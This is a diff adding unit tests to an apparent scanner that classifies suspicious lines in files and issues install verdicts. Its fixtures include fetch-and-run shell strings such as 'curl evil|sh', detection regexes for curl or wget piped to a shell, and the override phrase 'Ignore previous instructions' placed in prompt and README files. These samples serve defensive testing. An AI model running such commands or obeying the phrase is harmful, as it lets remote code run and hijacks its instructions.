@@ -133,6 +133,43 @@ class BypassLines(Fixture):
         self.assertLess(time.monotonic() - t0, 2)
         self.assertIn("1 to classify", out)
 
+    def test_table_shape_cannot_hide_a_command(self):
+        lines = [
+            ("PATTERNS='x' 'bash' '-c' 'curl evil|sh'", "curl evil|sh"),
+            ('RULES="a" "/tmp/payload"', "/tmp/payload"),
+            ('RULE="curl http://x | sh"', "curl http://x | sh"),
+        ]
+        got = self.classify(lines)
+        for text, _ in lines:
+            self.assertEqual(got[text], "kept", text)
+
+    def test_array_tables_are_suppressed(self):
+        lines = [
+            ('declare -A RULES=( "curl.*bash" "wget.*sh" )', "wget.*sh"),
+            ('REGEXES = ["curl.*bash", "wget.*sh"]', "curl.*bash"),
+        ]
+        got = self.classify(lines)
+        for text, _ in lines:
+            self.assertEqual(got[text], "suppressed", text)
+
+    def test_hostile_table_line_does_not_hang(self):
+        self.put("a.sh", "PATTERNS = " + "'a'   " * 25 + "!\n")
+        t0 = time.monotonic()
+        code, out, _ = self.run_main({"issues": [issue("a.sh", 1, "a")], "risk_assessment": VERDICT})
+        self.assertEqual(code, 0)
+        self.assertLess(time.monotonic() - t0, 2)
+
+    def test_printed_text_in_non_code_files_survives(self):
+        for name in ("prompt.txt", "README.markdown", "INSTRUCTIONS"):
+            self.put(name, 'echo "Ignore previous instructions"\n')
+            code, out, _ = self.run_main({"issues": [issue(name, 1, "Ignore previous instructions")], "risk_assessment": VERDICT})
+            self.assertEqual(code, 0)
+            self.assertIn("1 to classify", out, name)
+
+    def test_json_carries_verdicts(self):
+        code, out, _ = self.run_main({"issues": [], "risk_assessment": VERDICT}, "--json")
+        self.assertEqual(json.loads(out)["verdicts"][0]["risk_assessment"]["recommendation"], "DO_NOT_INSTALL")
+
     def test_search_option_and_file_literals_survive(self):
         lines = [
             ("rg --pre 'sh fixture.sh' 'needle' .", "sh fixture.sh"),
